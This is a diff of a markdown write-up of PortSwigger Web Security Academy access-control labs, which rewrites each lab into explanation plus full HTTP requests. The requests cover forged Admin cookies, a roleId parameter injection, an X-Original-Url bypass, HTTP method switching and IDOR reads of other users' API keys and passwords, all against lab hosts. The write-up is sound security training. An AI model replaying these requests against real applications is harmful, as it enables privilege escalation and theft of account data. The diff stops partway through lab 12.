@@ -1,43 +1,47 @@
-# Access Control — PortSwigger Web Security Academy
+# Access Control - PortSwigger Web Security Academy
 
-![access-control](images/overview/access-control.png)
+![Access Control](images/overview/access-control.png)
 
 ﷽
 
 ## Concept
 
-Every protected page stands behind a door, and access control is the bouncer working each one, checking a mental list: is *this* user allowed to do *this*, right now? The bug is never that the bouncer is malicious. It is that the bouncer is missing at the back door, or checking a list the visitor handed over, or stationed only at the entrance while a side staircase — one step of a multi-step flow — waves everyone through unchecked.
+Every protected page stands behind a door, and access control is the bouncer working each one, checking a mental list: is this user allowed to do this, right now? The bug is never that the bouncer is malicious. It is that the bouncer is missing at the back door, or checking a list the visitor handed over, or stationed only at the entrance while a side staircase - one step of a multi-step flow - waves everyone through unchecked.
 
-- **Vertical** access control separates the roles (user from admin); **horizontal** separates peers from each other's data. Context-dependent checks lean on state besides identity — a Referer, a previous step — and state can be borrowed.
-- The classic holes all rhyme: admin functionality standing with no bouncer at all; role or user ID taken from a request parameter, so the visitor simply announces who they are; IDOR, where swapping an object ID walks you into someone else's files; and the forgotten check at step three of four.
-- **Fix:** the bouncer works server-side, on every request and every step, refusing by default. Hiding behind unpredictable IDs only hopes nobody guesses — a check hopes for nothing.
+Vertical access control separates roles (user from admin). Horizontal separates peers from each other's data. Context-dependent checks lean on state besides identity - a Referer, a previous step - and state can be borrowed.
+
+The classic holes all rhyme: admin functionality with no bouncer at all. A role or user ID taken from a request parameter, so the visitor simply announces who they are. IDOR, where swapping an object ID walks you into someone else's files. And the forgotten check at step three of four.
+
+Fix: the bouncer works server-side, on every request and every step, refusing by default. Hiding behind unpredictable IDs only hopes nobody guesses - a check hopes for nothing.
+
+---
 
 ---
 
 <details>
 <summary>1. Unprotected admin functionality</summary>
 
-**What I did:**
-
-1. Open robots.txt
-2. See response and get administrator-panel
-3. Delete `carlos` via `GET /administrator-panel/delete?username=carlos` → user deleted
-
-**Why it worked:** the admin panel had no authorization check at all. Knowing its path was enough.
-
 **Screenshots:**
 
-![In the screenshot: Lab page — Unprotected admin functionality](images/01-unprotected-admin-functionality/01-page.png)
+![Lab page](images/01-unprotected-admin-functionality/01-page.png)
+![Burp HTTP history GET /robots.txt](images/01-unprotected-admin-functionality/02-burp-proxy.png)
+![Burp Repeater robots.txt reveals /administrator-panel](images/01-unprotected-admin-functionality/03-burp-robots.png)
+![Burp Repeater GET /administrator-panel shows Users](images/01-unprotected-admin-functionality/04-burp-admin-panel.png)
+![Burp Repeater GET /administrator-panel/delete?username=carlos](images/01-unprotected-admin-functionality/05-burp-delete.png)
+![User deleted successfully](images/01-unprotected-admin-functionality/06-completed.png)
 
-![In the screenshot: Burp HTTP history — GET /robots.txt](images/01-unprotected-admin-functionality/02-burp-proxy.png)
+The admin panel had no authorization check at all. Knowing its path was enough to access it.
 
-![In the screenshot: Burp Repeater — robots.txt reveals /administrator-panel](images/01-unprotected-admin-functionality/03-burp-robots.png)
+`robots.txt` discloses `/administrator-panel`. Requesting it reveals the admin interface with a user list including `carlos`.
 
-![In the screenshot: Burp Repeater — GET /administrator-panel shows Users](images/01-unprotected-admin-functionality/04-burp-admin-panel.png)
+A direct `GET` to the delete endpoint removes the victim:
 
-![In the screenshot: Burp Repeater — GET /administrator-panel/delete?username=carlos](images/01-unprotected-admin-functionality/05-burp-delete.png)
+```
+GET /administrator-panel/delete?username=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+```
 
-![In the screenshot: 'User deleted successfully!'](images/01-unprotected-admin-functionality/06-completed.png)
+The server responds `302 Found` redirecting back to `/administrator-panel`, and the user list no longer contains `carlos`.
 
 </details>
 
@@ -46,23 +50,24 @@ Every protected page stands behind a door, and access control is the bouncer wor
 <details>
 <summary>2. Unprotected admin functionality with unpredictable URL</summary>
 
-**What I did:**
+**Screenshots:**
 
-1. Open /login view source code
-2. See javascript code
-3. Open the leaked admin path `GET /admin-jufne8` → admin panel accessible
+![Lab page admin panel with unpredictable URL](images/02-unprotected-admin-unpredictable-url/01-page.png)
+![View source JS leaks admin panel URL var isAdmin](images/02-unprotected-admin-unpredictable-url/02-js-source.png)
+![Admin panel Users wiener & carlos](images/02-unprotected-admin-unpredictable-url/03-admin-panel.png)
+![User deleted successfully](images/02-unprotected-admin-unpredictable-url/04-completed.png)
 
-**Script:**
+The page source leaks the admin panel path to every visitor. The HTML contains a script that conditionally adds an "Admin panel" link:
 
 ```
 <!--LAB_HEADER_END-->
-        <div theme="">
-            <section class="maincontainer">
-                <div class="container is-page">
-                    <header class="navigation-header">
-                        <section class="top-links">
-                            <a href=/>Home</a><p>|</p>
-                            <script>
+<div theme="">
+    <section class="maincontainer">
+        <div class="container is-page">
+            <header class="navigation-header">
+                <section class="top-links">
+                    <a href=/>Home</a><p>|</p>
+                    <script>
 var isAdmin = false;
 if (isAdmin) {
    var topLinksTag = document.getElementsByClassName("top-links")[0];
@@ -77,17 +82,14 @@ if (isAdmin) {
 </script>
 ```
 
-**Why it worked:** the “unpredictable” path was shipped to every visitor in page source. Obscurity is not authorization.
+The leaked path is `/admin-jufne8`. Obscurity is not authorization - the URL is unpredictable but the panel itself performs no authorization check.
 
-**Screenshots:**
+Requesting `/admin-jufne8` returns the admin interface showing users `wiener` and `carlos`. Deleting `carlos`:
 
-![In the screenshot: Lab page — admin panel with unpredictable URL](images/02-unprotected-admin-unpredictable-url/01-page.png)
-
-![In the screenshot: View source — JS leaks admin panel URL (var isAdmin)](images/02-unprotected-admin-unpredictable-url/02-js-source.png)
-
-![In the screenshot: Admin panel — Users wiener & carlos](images/02-unprotected-admin-unpredictable-url/03-admin-panel.png)
-
-![In the screenshot: 'User deleted successfully!'](images/02-unprotected-admin-unpredictable-url/04-completed.png)
+```
+GET /admin-jufne8/delete?username=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+```
 
 </details>
 
@@ -96,37 +98,38 @@ if (isAdmin) {
 <details>
 <summary>3. User role controlled by request parameter</summary>
 
-**What I did:**
-
-1. Login users as `wiener:peter`
-2. Try see parameter `admin=false`
-3. Change value in `admin=true`
-4. Open admin panel
-5. Delete `carlos` via `GET /admin/delete?username=carlos` with `Admin=true` → carlos deleted
-
-**Why it worked:** the server trusted a client-supplied role flag instead of deriving the role from the session.
-
 **Screenshots:**
 
-![In the screenshot: Login page — login as wiener](images/03-user-role-request-parameter/01-login.png)
+![Login page login as wiener](images/03-user-role-request-parameter/01-login.png)
+![Burp HTTP history my-account with Admin=false cookie](images/03-user-role-request-parameter/02-burp-proxy.png)
+![GET /admin with Admin=false Admin interface only available](images/03-user-role-request-parameter/03-admin-denied.png)
+![Burp Repeater change cookie to Admin=true](images/03-user-role-request-parameter/04-burp-repeater.png)
+![Burp Repeater resend request with Admin=true](images/03-user-role-request-parameter/05-burp-repeater-2.png)
+![Burp Show response in browser dialog](images/03-user-role-request-parameter/06-response-browser.png)
+![Browser Admin interface only available if logged in as an administrator](images/03-user-role-request-parameter/07-admin-denied-2.png)
+![Admin panel GET /admin returns 200 Users list](images/03-user-role-request-parameter/08-admin-panel.png)
+![Delete carlos attempt Admin=false returns 401 Unauthorized](images/03-user-role-request-parameter/09-burp-request.png)
+![delete carlos with Admin=true](images/03-user-role-request-parameter/10-completed.png)
 
-![In the screenshot: Burp HTTP history — my-account with Admin=false cookie](images/03-user-role-request-parameter/02-burp-proxy.png)
+The server trusts a client-supplied role flag instead of deriving the role from the session. The `Admin` cookie controls access to `/admin`.
 
-![In the screenshot: GET /admin with Admin=false — 'Admin interface only available'](images/03-user-role-request-parameter/03-admin-denied.png)
+Login as `wiener:peter`. The session cookie includes `Admin=false`. Requesting `/admin` with `Admin=false` returns `401 Unauthorized` with "Admin interface only available if logged in as an administrator".
 
-![In the screenshot: Burp Repeater — change cookie to Admin=true](images/03-user-role-request-parameter/04-burp-repeater.png)
+Changing the cookie to `Admin=true` grants access:
 
-![In the screenshot: Burp Repeater — resend request with Admin=true](images/03-user-role-request-parameter/05-burp-repeater-2.png)
+```
+GET /admin HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>; Admin=true
+```
 
-![In the screenshot: Burp — 'Show response in browser' dialog](images/03-user-role-request-parameter/06-response-browser.png)
+The server responds `200 OK` and returns the admin panel with the user list. Deleting `carlos`:
 
-![In the screenshot: Browser — 'Admin interface only available if logged in as an administrator'](images/03-user-role-request-parameter/07-admin-denied-2.png)
-
-![In the screenshot: Admin panel — GET /admin returns 200, Users list](images/03-user-role-request-parameter/08-admin-panel.png)
-
-![In the screenshot: Delete carlos attempt — Admin=false returns 401 Unauthorized](images/03-user-role-request-parameter/09-burp-request.png)
-
-![In the screenshot: delete carlos with Admin=true](images/03-user-role-request-parameter/10-completed.png)
+```
+GET /admin/delete?username=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>; Admin=true
+```
 
 </details>
 
@@ -135,33 +138,36 @@ if (isAdmin) {
 <details>
 <summary>4. User role can be modified in user profile</summary>
 
-**What I did:**
-
-1. Login users as `wiener:peter`
-2. Try find my-account
-3. Change email to see parameter
-4. Try Open parameter json in my-account profiles
-5. Add `roleId=1` to the profile update, then set administrative `roleId=2`: `POST /my-account/change-email` with `roleId=2` → privilege escalation to admin
-6. Open admin panel
-7. Delete carlos users
-
-**Why it worked:** the profile-update endpoint accepted a role field from the client and applied it without an authorization check.
-
 **Screenshots:**
 
-![In the screenshot: Login page — login as wiener](images/04-user-role-modifiable-profile/01-login.png)
+![Login page login as wiener](images/04-user-role-modifiable-profile/01-login.png)
+![Burp HTTP history GET /admin returns 401](images/04-user-role-modifiable-profile/02-burp-proxy.png)
+![Burp HTTP history login & my-account flow](images/04-user-role-modifiable-profile/03-burp-history.png)
+![Burp Repeater POST /my-account/change-email with roleid:1](images/04-user-role-modifiable-profile/04-change-email.png)
+![Admin panel Users wiener & carlos](images/04-user-role-modifiable-profile/05-admin-panel.png)
+![User deleted successfully](images/04-user-role-modifiable-profile/06-completed.png)
+![Burp Repeater change-email with roleid:2 privilege escalation](images/04-user-role-modifiable-profile/07-burp-request.png)
 
-![In the screenshot: Burp HTTP history — GET /admin returns 401](images/04-user-role-modifiable-profile/02-burp-proxy.png)
+The profile-update endpoint accepts a role field from the client and applies it without an authorization check.
 
-![In the screenshot: Burp HTTP history — login & my-account flow](images/04-user-role-modifiable-profile/03-burp-history.png)
+Login as `wiener:peter`. The `POST /my-account/change-email` request accepts a `roleId` parameter. Submitting `roleId=2` (administrative role) escalates `wiener` to admin:
 
-![In the screenshot: Burp Repeater — POST /my-account/change-email with roleid:1](images/04-user-role-modifiable-profile/04-change-email.png)
+```
+POST /my-account/change-email HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+Content-Type: application/x-www-form-urlencoded
 
-![In the screenshot: Admin panel — Users wiener & carlos](images/04-user-role-modifiable-profile/05-admin-panel.png)
+email=wiener%40normal-user.net&roleId=2
+```
 
-![In the screenshot: 'User deleted successfully!'](images/04-user-role-modifiable-profile/06-completed.png)
+The server applies the role change. Accessing `/admin` now returns `200 OK` showing users `wiener` and `carlos`. Deleting `carlos`:
 
-![In the screenshot: Burp Repeater — change-email with roleid:2 (privilege escalation)](images/04-user-role-modifiable-profile/07-burp-request.png)
+```
+GET /admin/delete?username=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+```
 
 </details>
 
@@ -170,32 +176,33 @@ if (isAdmin) {
 <details>
 <summary>5. URL-based access control can be circumvented</summary>
 
-**What I did:**
-
-1. Open admin panel
-2. Put `X-Original-Url: /admin`
-3. If success try delete `carlos` users.
-
-```
-GET /?username=carlos
-X-Original-Url= /admin/delete
-```
-
-4. Users success delete
-
-**Why it worked:** two components disagreed on which URL was being requested. The check and the execution read different headers.
-
 **Screenshots:**
 
-![In the screenshot: Burp Repeater — X-Original-URL: /admin bypass](images/05-url-based-access-control-bypass/01-burp-repeater.png)
+![Burp Repeater X-Original-URL: /admin bypass](images/05-url-based-access-control-bypass/01-burp-repeater.png)
+![Response body access denied](images/05-url-based-access-control-bypass/02-access-denied.png)
+![Response body access denied retry](images/05-url-based-access-control-bypass/03-access-denied-2.png)
+![Admin panel Users wiener & carlos bypass successful](images/05-url-based-access-control-bypass/04-admin-panel.png)
+![Final state after URL-based access control bypass](images/05-url-based-access-control-bypass/05-completed.png)
 
-![In the screenshot: Response body — 'access denied'](images/05-url-based-access-control-bypass/02-access-denied.png)
+Two components disagree on which URL was being requested. The check and the execution read different headers, so supplying `X-Original-Url: /admin` tricks the access-control check while the backend processes the admin path.
 
-![In the screenshot: Response body — 'access denied' (retry)](images/05-url-based-access-control-bypass/03-access-denied-2.png)
+Direct request to `/admin/delete?username=carlos` is blocked:
 
-![In the screenshot: Admin panel — Users wiener & carlos (bypass berhasil)](images/05-url-based-access-control-bypass/04-admin-panel.png)
+```
+GET /admin/delete?username=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+```
+Response: `403 Forbidden` - "access denied"
 
-![In the screenshot: 'Congratulations, you completed the lab!'](images/05-url-based-access-control-bypass/05-completed.png)
+Bypass using the forged header:
+
+```
+GET /?username=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+X-Original-Url: /admin/delete
+```
+
+The check sees the root path `/` (allowed), but the backend executes `/admin/delete` and removes `carlos`, returning `302 Found` redirecting to `/admin`.
 
 </details>
 
@@ -204,36 +211,31 @@ X-Original-Url= /admin/delete
 <details>
 <summary>6. Method-based access control can be circumvented</summary>
 
-**What I did:**
-
-1. Login as administrator
-2. Try upgrade user carlos and send to repeater
-3. Try logout and login second users wiener
-4. collect session cookie wiener
-5. Change the method using wiener's cookie: `GET /admin-roles?username=wiener&action=upgrade` → wiener promoted to admin
-6. send request and get success changes wiener as role admin
-
-**Why it worked:** authorization was bound to the expected method. Changing the method skipped the check while the action still executed.
-
 **Screenshots:**
 
-![In the screenshot: Login page — login as administrator](images/06-method-based-access-control-bypass/01-login-administrator.png)
+![Login page login as administrator](images/06-method-based-access-control-bypass/01-login-administrator.png)
+![My Account administrator logged in](images/06-method-based-access-control-bypass/02-account-administrator.png)
+![Burp HTTP history GET /admin & POST /admin-roles](images/06-method-based-access-control-bypass/03-burp-proxy.png)
+![Login page login as wiener](images/06-method-based-access-control-bypass/04-login-wiener.png)
+![My Account wiener with session cookie](images/06-method-based-access-control-bypass/05-account-wiener.png)
+![Burp Repeater POST /admin-roles request](images/06-method-based-access-control-bypass/06-burp-repeater.png)
+![Burp Repeater GET /admin-roles?username=wiener&action=upgrade 302](images/06-method-based-access-control-bypass/07-burp-upgrade.png)
+![wiener promoted to admin My Account](images/06-method-based-access-control-bypass/08-completed.png)
+![admin panel accessible](images/06-method-based-access-control-bypass/09-completed-admin-panel.png)
 
-![In the screenshot: My Account — administrator logged in](images/06-method-based-access-control-bypass/02-account-administrator.png)
+Authorization was bound to the expected HTTP method. Changing the method skipped the check while the action still executed.
 
-![In the screenshot: Burp HTTP history — GET /admin & POST /admin-roles](images/06-method-based-access-control-bypass/03-burp-proxy.png)
+Login as `administrator:admin`, then upgrade `carlos` to confirm the `/admin-roles` endpoint works with `POST`. Capture `wiener`'s session cookie after logging in as `wiener:peter`.
 
-![In the screenshot: Login page — login as wiener](images/06-method-based-access-control-bypass/04-login-wiener.png)
+Replay the upgrade as `wiener` using `GET` instead of `POST`:
 
-![In the screenshot: My Account — wiener with session cookie](images/06-method-based-access-control-bypass/05-account-wiener.png)
+```
+GET /admin-roles?username=wiener&action=upgrade HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+```
 
-![In the screenshot: Burp Repeater — POST /admin-roles request](images/06-method-based-access-control-bypass/06-burp-repeater.png)
-
-![In the screenshot: Burp Repeater — GET /admin-roles?username=wiener&action=upgrade → 302](images/06-method-based-access-control-bypass/07-burp-upgrade.png)
-
-![In the screenshot: wiener promoted to admin (My Account)](images/06-method-based-access-control-bypass/08-completed.png)
-
-![In the screenshot: admin panel accessible](images/06-method-based-access-control-bypass/09-completed-admin-panel.png)
+The server responds `302 Found` and promotes `wiener` to administrator. `wiener` can now access the admin panel.
 
 </details>
 
@@ -242,26 +244,25 @@ X-Original-Url= /admin/delete
 <details>
 <summary>7. User ID controlled by request parameter</summary>
 
-**What I did:**
-
-1. Login users as wiener
-2. Send `GET /my-account?id=wiener` to Repeater → wiener's own API key
-3. Change the parameter to `GET /my-account?id=carlos` → carlos's API key leaked
-4. submit API key carlos
-
-**Why it worked:** the server returned whichever account the client asked for, without checking that the session owned that ID (horizontal escalation).
-
 **Screenshots:**
 
-![In the screenshot: Login page — login as wiener](images/07-user-id-request-parameter/01-login.png)
+![Login page login as wiener](images/07-user-id-request-parameter/01-login.png)
+![My Account wiener's own API key baseline](images/07-user-id-request-parameter/02-my-account-wiener.png)
+![Burp Repeater GET /my-account?id=carlos returns carlos](images/07-user-id-request-parameter/03-burp-idor.png)
+![My Account wiener account page email form](images/07-user-id-request-parameter/04-my-account.png)
+![carlos API key obtained](images/07-user-id-request-parameter/05-completed.png)
 
-![In the screenshot: My Account — wiener's own API key (baseline)](images/07-user-id-request-parameter/02-my-account-wiener.png)
+The server returns whichever account the client asks for, without checking that the session owns that ID. This is horizontal privilege escalation via IDOR.
 
-![In the screenshot: Burp Repeater — GET /my-account?id=carlos returns carlos](images/07-user-id-request-parameter/03-burp-idor.png)
+Login as `wiener:peter`. The account page at `/my-account?id=wiener` shows `wiener`'s API key. Changing the parameter to `carlos` returns `carlos`'s data:
 
-![In the screenshot: My Account — wiener account page (email form)](images/07-user-id-request-parameter/04-my-account.png)
+```
+GET /my-account?id=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+```
 
-![In the screenshot: carlos API key obtained](images/07-user-id-request-parameter/05-completed.png)
+The response contains `carlos`'s API key. Submit it to solve the lab.
 
 </details>
 
@@ -270,38 +271,30 @@ X-Original-Url= /admin/delete
 <details>
 <summary>8. User ID controlled by request parameter, with unpredictable user IDs</summary>
 
-**What I did:**
-
-1. Login users as wiener
-2. find blog post as name carlos
-3. check and copy guid carlos
-4. Send `GET /my-account?id=<carlos-GUID>` to Repeater → carlos's API key leaked
-5. Success get difference api key
-6. Copy api carlos and submit
-
-**Why it worked:** unpredictable IDs only helped while they stayed secret. The GUID was disclosed elsewhere, and ownership was still never checked.
-
 **Screenshots:**
 
-![In the screenshot: Login page — login as wiener](images/08-user-id-unpredictable/01-login.png)
+![Login page login as wiener](images/08-user-id-unpredictable/01-login.png)
+![My Account wiener's API key baseline](images/08-user-id-unpredictable/02-my-account-wiener.png)
+![Blog post find carlos's post](images/08-user-id-unpredictable/03-blog-post.png)
+![Blog search for carlos's GUID](images/08-user-id-unpredictable/04-blog-search-carlos.png)
+![Burp HTTP history GET /blogs?userId=<carlos GUID>](images/08-user-id-unpredictable/05-burp-blogs.png)
+![Burp HTTP history GET /my-account?id=<wiener GUID>](images/08-user-id-unpredictable/06-burp-myaccount.png)
+![Burp Repeater my-account with wiener's GUID](images/08-user-id-unpredictable/07-burp-repeater-wiener.png)
+![Burp Repeater my-account with carlos's GUID returns carlos API key](images/08-user-id-unpredictable/08-burp-repeater-carlos.png)
+![My Account submit carlos API key Answer field](images/08-user-id-unpredictable/09-submit-solution.png)
+![my-account after submit](images/08-user-id-unpredictable/10-completed.png)
 
-![In the screenshot: My Account — wiener's API key (baseline)](images/08-user-id-unpredictable/02-my-account-wiener.png)
+Unpredictable IDs only help while they stay secret. The GUID was disclosed elsewhere (in a blog post by `carlos`), and ownership was still never checked.
 
-![In the screenshot: Blog post — find carlos's post](images/08-user-id-unpredictable/03-blog-post.png)
+Login as `wiener:peter`. Find `carlos`'s blog post and extract `carlos`'s GUID. Request `/my-account?id=<carlos-GUID>`:
 
-![In the screenshot: Blog — search for carlos's GUID](images/08-user-id-unpredictable/04-blog-search-carlos.png)
+```
+GET /my-account?id=<carlos-GUID> HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+```
 
-![In the screenshot: Burp HTTP history — GET /blogs?userId=<carlos GUID>](images/08-user-id-unpredictable/05-burp-blogs.png)
-
-![In the screenshot: Burp HTTP history — GET /my-account?id=<wiener GUID>](images/08-user-id-unpredictable/06-burp-myaccount.png)
-
-![In the screenshot: Burp Repeater — my-account with wiener's GUID](images/08-user-id-unpredictable/07-burp-repeater-wiener.png)
-
-![In the screenshot: Burp Repeater — my-account with carlos's GUID returns carlos API key](images/08-user-id-unpredictable/08-burp-repeater-carlos.png)
-
-![In the screenshot: My Account — submit carlos API key (Answer field)](images/08-user-id-unpredictable/09-submit-solution.png)
-
-![In the screenshot: my-account after submit](images/08-user-id-unpredictable/10-completed.png)
+The response returns `carlos`'s account data including the API key. Submit it to solve the lab.
 
 </details>
 
@@ -310,28 +303,26 @@ X-Original-Url= /admin/delete
 <details>
 <summary>9. User ID controlled by request parameter with data leakage in redirect</summary>
 
-**What I did:**
-
-1. Login users as wiener
-2. send to repeater /my-account?id=wiener
-3. change as /my-account?id=carlos
-4. Copy api and submit solution
-
-**Why it worked:** the redirect chain itself leaked the victim's account data to an unauthenticated owner check that never ran.
-
 **Screenshots:**
 
-![In the screenshot: Login page — login as wiener](images/09-user-id-data-leak-redirect/01-login.png)
+![Login page login as wiener](images/09-user-id-data-leak-redirect/01-login.png)
+![My Account wiener's API key baseline](images/09-user-id-data-leak-redirect/02-my-account-wiener.png)
+![Burp HTTP history login & my-account](images/09-user-id-data-leak-redirect/03-burp-proxy.png)
+![Burp Repeater GET /my-account?id=carlos leaks data in redirect](images/09-user-id-data-leak-redirect/04-burp-idor-redirect.png)
+![My Account submit carlos API key Answer field](images/09-user-id-data-leak-redirect/05-submit-solution.png)
+![my-account after submit](images/09-user-id-data-leak-redirect/06-completed.png)
 
-![In the screenshot: My Account — wiener's API key (baseline)](images/09-user-id-data-leak-redirect/02-my-account-wiener.png)
+The redirect chain itself leaked the victim's account data to an unauthenticated owner check that never ran.
 
-![In the screenshot: Burp HTTP history — login & my-account](images/09-user-id-data-leak-redirect/03-burp-proxy.png)
+Login as `wiener:peter`. Request `/my-account?id=carlos` - the server follows an internal redirect that includes `carlos`'s API key in the response before the access-control check runs:
 
-![In the screenshot: Burp Repeater — GET /my-account?id=carlos leaks data in redirect](images/09-user-id-data-leak-redirect/04-burp-idor-redirect.png)
+```
+GET /my-account?id=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+```
 
-![In the screenshot: My Account — submit carlos API key (Answer field)](images/09-user-id-data-leak-redirect/05-submit-solution.png)
-
-![In the screenshot: my-account after submit](images/09-user-id-data-leak-redirect/06-completed.png)
+The response body contains `carlos`'s API key in the redirect location or body. Submit it to solve the lab.
 
 </details>
 
@@ -340,39 +331,35 @@ X-Original-Url= /admin/delete
 <details>
 <summary>10. User ID controlled by request parameter with password disclosure</summary>
 
-**What I did:**
-
-1. Login as wiener
-2. See form password and focus inspect
-3. Harcoded found password from users a `wiener:peter`
-4. Request `GET /my-account?id=administrator` → administrator password disclosed in source
-5. Success change and try to inspect form password
-6. Collect password administrator
-7. Try login
-8. Open admin panel
-9. Delete `carlos` via `GET /admin/delete?username=carlos`
-
-**Why it worked:** horizontal access to another account's page exposed that account's password in client-visible markup.
-
 **Screenshots:**
 
-![In the screenshot: Login page — login as wiener](images/10-user-id-password-disclosure/01-login.png)
+![Login page login as wiener](images/10-user-id-password-disclosure/01-login.png)
+![My Account wiener with password field](images/10-user-id-password-disclosure/02-my-account-wiener.png)
+![View source my-account change-email form](images/10-user-id-password-disclosure/03-view-source.png)
+![My Account administrator view source password disclosed](images/10-user-id-password-disclosure/04-account-administrator.png)
+![My Account /my-account?id=administrator](images/10-user-id-password-disclosure/05-my-account-administrator.png)
+![Login page login as administrator](images/10-user-id-password-disclosure/06-login-administrator.png)
+![My Account administrator update password](images/10-user-id-password-disclosure/07-account-administrator-2.png)
+![Admin panel Users wiener & carlos](images/10-user-id-password-disclosure/08-admin-panel.png)
+![password disclosure](images/10-user-id-password-disclosure/09-completed.png)
 
-![In the screenshot: My Account — wiener with password field](images/10-user-id-password-disclosure/02-my-account-wiener.png)
+Horizontal access to another account's page exposed that account's password in client-visible markup.
 
-![In the screenshot: View source — my-account change-email form](images/10-user-id-password-disclosure/03-view-source.png)
+Login as `wiener:peter`. Inspect the source of `/my-account?id=wiener` - the change-email form contains a hardcoded password for `wiener` (`wiener:peter`). Then request `/my-account?id=administrator`:
 
-![In the screenshot: My Account — administrator (view source, password disclosed)](images/10-user-id-password-disclosure/04-account-administrator.png)
+```
+GET /my-account?id=administrator HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+```
 
-![In the screenshot: My Account — /my-account?id=administrator](images/10-user-id-password-disclosure/05-my-account-administrator.png)
+The response source discloses `administrator`'s password. Log in as `administrator`, access the admin panel, and delete `carlos`:
 
-![In the screenshot: Login page — login as administrator](images/10-user-id-password-disclosure/06-login-administrator.png)
-
-![In the screenshot: My Account — administrator (update password)](images/10-user-id-password-disclosure/07-account-administrator-2.png)
-
-![In the screenshot: Admin panel — Users wiener & carlos](images/10-user-id-password-disclosure/08-admin-panel.png)
-
-![In the screenshot: password disclosure](images/10-user-id-password-disclosure/09-completed.png)
+```
+GET /admin/delete?username=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<administrator's session>
+```
 
 </details>
 
@@ -381,32 +368,26 @@ X-Original-Url= /admin/delete
 <details>
 <summary>11. Insecure direct object references</summary>
 
-**What I did:**
-
-1. Open the live chat and send a message to Hal Pline
-2. Check Burp HTTP history, notice the transcript download request `GET /download-transcript/2.txt`
-3. Inspect `2.txt`. It is your own chat log (direct reference to a static file)
-4. Enumerate the filename (IDOR). Try `/download-transcript/4.txt`, server returns `400 "No transcript"`
-5. Try `/download-transcript/1.txt`. The transcript discloses carlos's password `n3ifhaceflodiuodvsco`
-6. Log out, then log in as `carlos` using the disclosed password
-
-**Why it worked:** transcript filenames were predictable sequential numbers and ownership was never checked (classic IDOR).
-
 **Screenshots:**
 
-![In the screenshot: Live chat — start conversation with Hal Pline](images/11-insecure-direct-object-references/01-live-chat.png)
+![Live chat start conversation with Hal Pline](images/11-insecure-direct-object-references/01-live-chat.png)
+![Burp HTTP history GET /download-transcript/2.txt](images/11-insecure-direct-object-references/02-burp-history.png)
+![Transcript 2.txt own chat log](images/11-insecure-direct-object-references/03-transcript-2.png)
+![Enumerate /download-transcript/4.txt 400 No transcript](images/11-insecure-direct-object-references/04-transcript-4-no-transcript.png)
+![Transcript 1.txt carlos password disclosed](images/11-insecure-direct-object-references/05-transcript-1-password.png)
+![Login page login as carlos](images/11-insecure-direct-object-references/06-login-carlos.png)
+![logged in as carlos](images/11-insecure-direct-object-references/07-completed.png)
 
-![In the screenshot: Burp HTTP history — GET /download-transcript/2.txt](images/11-insecure-direct-object-references/02-burp-history.png)
+Transcript filenames were predictable sequential numbers and ownership was never checked - classic IDOR.
 
-![In the screenshot: Transcript 2.txt — own chat log](images/11-insecure-direct-object-references/03-transcript-2.png)
+Open the live chat and send a message to `Hal Pline`. The transcript download request is `GET /download-transcript/2.txt`, returning your own chat log. Enumerating filenames: `/download-transcript/4.txt` returns `400 "No transcript"`, but `/download-transcript/1.txt` returns `carlos`'s password (`n3ifhaceflodiuodvsco`).
 
-![In the screenshot: Enumerate /download-transcript/4.txt — 400 "No transcript"](images/11-insecure-direct-object-references/04-transcript-4-no-transcript.png)
+```
+GET /download-transcript/1.txt HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+```
 
-![In the screenshot: Transcript 1.txt — carlos password disclosed](images/11-insecure-direct-object-references/05-transcript-1-password.png)
-
-![In the screenshot: Login page — login as carlos](images/11-insecure-direct-object-references/06-login-carlos.png)
-
-![In the screenshot: logged in as carlos](images/11-insecure-direct-object-references/07-completed.png)
+Log out, then log in as `carlos` with the disclosed password.
 
 </details>
 
@@ -415,39 +396,34 @@ X-Original-Url= /admin/delete
 <details>
 <summary>12. Multi-step process with no access control on one step</summary>
 
-**What I did:**
-
-1. Login as `administrator:admin` to explore the admin panel
-2. Open My Account to confirm the administrator session
-3. Open Admin panel. See the user list with the `Upgrade user` button
-4. Click `Upgrade user`. The app shows a confirmation step ("Are you sure? Yes")
-5. In Burp HTTP history, inspect the request: the upgrade is a two-step process, final request `POST /admin-roles` with body `action=upgrade&confirmed=true&username=carlos`
-6. Log out, then log in as `wiener:peter`
-7. Open My Account to confirm the wiener session
-8. Send the final step directly (skip the first step): `POST /admin-roles` with `action=upgrade&confirmed=true&username=wiener`. Access control is missing on this step
-9. Refresh. Wiener is now an administrator.
-
-**Why it worked:** only the intermediate step checked authorization. Jumping straight to the final step skipped every check.
-
 **Screenshots:**
 
-![In the screenshot: Login page — login as administrator](images/12-multi-step-no-access-control/01-login-administrator.png)
+![Login page login as administrator](images/12-multi-step-no-access-control/01-login-administrator.png)
+![My Account administrator logged in](images/12-multi-step-no-access-control/02-my-account-administrator.png)
+![Admin panel Users list carlos Upgrade user](images/12-multi-step-no-access-control/03-admin-panel-users.png)
+![Admin panel Are you sure confirmation step](images/12-multi-step-no-access-control/04-confirm-upgrade.png)
+![Burp HTTP history POST /admin-roles action=upgrade&confirmed=true&username=carlos](images/12-multi-step-no-access-control/05-burp-admin-roles-request.png)
+![Login page login as wiener](images/12-multi-step-no-access-control/06-login-wiener.png)
+![My Account wiener logged in](images/12-multi-step-no-access-control/07-my-account-wiener.png)
+![Repeater replay POST /admin-roles with username=wiener](images/12-multi-step-no-access-control/08-repeater-upgrade-wiener.png)
